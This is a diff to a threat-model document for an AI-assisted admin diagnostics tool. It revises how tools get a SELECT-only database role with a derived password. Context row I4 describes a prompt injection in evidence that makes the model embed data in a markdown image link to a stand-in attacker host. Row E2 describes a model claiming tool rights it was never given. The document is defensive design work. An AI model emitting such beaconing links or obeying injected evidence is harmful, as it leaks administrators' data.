@@ -78,7 +78,12 @@ flowchart TD
 - **TB4 — Tools ↔ database.** Tools reach the database only through the dedicated
   SELECT-only role, on a declared allowlist that names relations **and, where the
   relation carries anything a tool should never read, the individual columns** — never
-  the superuser `DATABASE_URL` (ADR-007). **A `server_owned` source is the exception, and it
+  the superuser `DATABASE_URL` (ADR-007). Since the ADR-007 addendum (18 Dec 2026)
+  every deploy creates or repairs that role, and its password is derived one-way from
+  the application's database password, so whoever holds the application's password
+  can compute it; that grants strictly less than they already hold. When the role is
+  absent or refused, each record lookup is refused at the credential gate and nothing
+  else changes. **A `server_owned` source is the exception, and it
   is the one worth being precise about** (AID-6A, tightened by AID-7b #2786). It reads
   a first-party calculation rather than issuing model-chosen SQL — so it crosses no
   *allowlist* boundary, gains no privilege, and passes the same authorization,
@@ -139,7 +144,7 @@ flowchart TD
 | I4 | **Information disclosure** | TB7 | An injection in evidence steers the answer to embed authorized in-scope data in a markdown image/link (`![](https://attacker/?d=…)`) that the shell renders, beaconing it out of the admin's browser. | Model answer treated as untrusted output; shell renders inert text only (no auto-image, no arbitrary link, no `data:`); strict `img-src`/`connect-src` CSP blocks egress (ADR-008). |
 | D1 | **Denial of service / spend** | TB3/TB5 | A crafted question drives an unbounded tool loop or spend spike. | Dedicated fail-closed budget; per-round-trip reserve; hard loop-round/tool/timeout bounds; per-IP/admin/global limiters (ADR-005). |
 | D2 | **Denial of service** | TB4 | A heavy query exhausts the database. | Read-only transaction + statement timeout; bounded result size (ADR-007, ADR-003). |
-| E1 | **Elevation of privilege** | TB4 | A tool flaw runs with superuser rights. | Tools never use `DATABASE_URL`; dedicated non-superuser SELECT-only role (ADR-007). |
+| E1 | **Elevation of privilege** | TB4 | A tool flaw runs with superuser rights. | Record lookups never connect as the application's role; dedicated non-superuser SELECT-only role, created or repaired by every deploy and verified with the server before use, else the lookup is refused (ADR-007 and its addendum). Its derived password gives nobody more than the application's own password already does. |
 | E2 | **Elevation of privilege** | TB3 | The model "grants itself" a tool by asserting authority in its output. | Model output/evidence never authorizes; only the caller's fresh permission + loop budget do (ADR-002, ADR-003). |
 | E3 | **Elevation via config travel** | TB6 | A config bundle silently enables a paid provider on another instance. | Diagnostics config is deployment-local and non-travelling; credential never travels (ADR-006). |
 
